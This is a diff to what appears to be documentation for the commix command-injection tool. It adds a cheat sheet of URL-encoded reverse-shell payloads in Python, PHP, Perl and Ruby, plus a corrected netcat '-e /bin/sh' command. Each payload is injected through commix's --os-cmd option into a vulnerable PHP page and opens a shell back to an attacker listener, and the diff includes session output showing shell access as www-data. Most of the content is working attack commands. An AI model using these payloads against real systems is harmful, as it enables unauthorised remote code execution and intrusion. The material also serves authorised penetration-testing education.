@@ -43,7 +43,7 @@ listening on [any] 1234 ...
 
 In a separate shell, run :
 
-`root@kali:~/commix# python commix.py --url="http://192.168.178.4/cmd/normal.php?addr=INJECT_HERE" --os-cmd="nc -e /bin/sh 192.168.178.3 1234`
+`root@kali:~/commix# python commix.py --url="http://192.168.178.4/cmd/normal.php?addr=INJECT_HERE" --os-cmd="nc -e /bin/sh 192.168.178.3 1234"`
 
 **Step 3. Enjoy netcat reverse shell.**
 ```
@@ -51,5 +51,54 @@ root@kali:~/commix# nc -lvp 1234
 listening on [any] 1234 ...
 connect to [192.168.178.3] from debian [192.168.178.4] 36746
 whoami
+www-data
+```
+
+#### 2. Netcat-without-netcat reverse shell
+In the following examples _(which are inspired by Pentestmonkey's post "[Reverse Shell Cheat Sheet](http://pentestmonkey.net/cheat-sheet/shells/reverse-shell-cheat-sheet)")_ we're setting up reverse shells to netcat, without using netcat!! Feel free to add your suggestions!
+
+**Step 1. Set up a netcat reverse shell.**
+
+In a shell on your machine run `nc -lvp 1234` to begin listening to inbound connections on port 1234. 
+```
+root@kali:~/commix# nc -lvp 1234
+listening on [any] 1234 ...
+```
+
+**Step 2. Choose one of the following netcat-without-netcat reverse shell payloads.**
+
+Execute one of the following netcat-without-netcat reverse shell payloads through commix as a command _(i.e via the "--os-cmd" option)_:
+
+**1. Python-reverse-shell:**
+
+`%60python+-c+'import+socket%2Csubprocess%2Cos%3Bs%3Dsocket.socket(socket.AF_INET%2Csocket.SOCK_STREAM)%3Bs.connect((%22192.168.178.3%22%2C1234))%3Bos.dup2(s.fileno()%2C0)%3B+os.dup2(s.fileno()%2C1)%3B+os.dup2(s.fileno()%2C2)%3Bp%3Dsubprocess.call([%22%2Fbin%2Fsh%22%2C%22-i%22])%3B'%60`
+
+
+**2. PHP-reverse-shell:**
+
+`%60php+-r+'%24sock%3Dfsockopen(%22192.168.178.3%22%2C1234)%3B+exec(%22%2Fbin%2Fsh+-i+<%263+>%263+2>%263%22)%3B'%60`
+
+
+**3. Perl-reverse-shell:**
+
+`%60perl+-e+'use+Socket%3B%24i%3D%22192.168.178.3%22%3B%24p%3D1234%3Bsocket(S%2CPF_INET%2CSOCK_STREAM%2Cgetprotobyname(%22tcp%22))%3Bif(connect(S%2Csockaddr_in(%24p%2Cinet_aton(%24i)))){open(STDIN%2C%22>%26S%22)%3Bopen(STDOUT%2C%22>%26S%22)%3Bopen(STDERR%2C%22>%26S%22)%3Bexec(%22%2Fbin%2Fsh+-i%22)%3B}%3B'%60`
+
+
+**4. Ruby-reverse-shell:**
+
+`%60ruby+-rsocket+-e'f%3DTCPSocket.open(%22192.168.178.3%22%2C1234).to_i%3Bexec+sprintf(%22%2Fbin%2Fsh+-i+<%26%25d+>%26%25d+2>%26%25d%22%2Cf%2Cf%2Cf)'%60`
+
+Let's suppose that you want a reverse shell on ip "192.168.178.3" and on port "1234" with Python-reverse-shell. Just type in a separate shell the following command :
+
+`root@kali:~/Desktop/commix# python commix.py --url="http://192.168.178.4/cmd/normal.php?addr=INJECT_HERE" --os-cmd="%60python+-c+'import+socket%2Csubprocess%2Cos%3Bs%3Dsocket.socket(socket.AF_INET%2Csocket.SOCK_STREAM)%3Bs.connect((%22192.168.178.3%22%2C1234))%3Bos.dup2(s.fileno()%2C0)%3B+os.dup2(s.fileno()%2C1)%3B+os.dup2(s.fileno()%2C2)%3Bp%3Dsubprocess.call([%22%2Fbin%2Fsh%22%2C%22-i%22])%3B'%60"
+`
+
+**Step 3. Enjoy your netcat-without-netcat reverse shell.**
+```
+root@kali:~# nc -lvp 1234
+listening on [any] 1234 ...
+connect to [192.168.178.3] from debian [192.168.178.4] 43712
+/bin/sh: 0: can't access tty; job control turned off
+$ whoami
 www-data
 ```
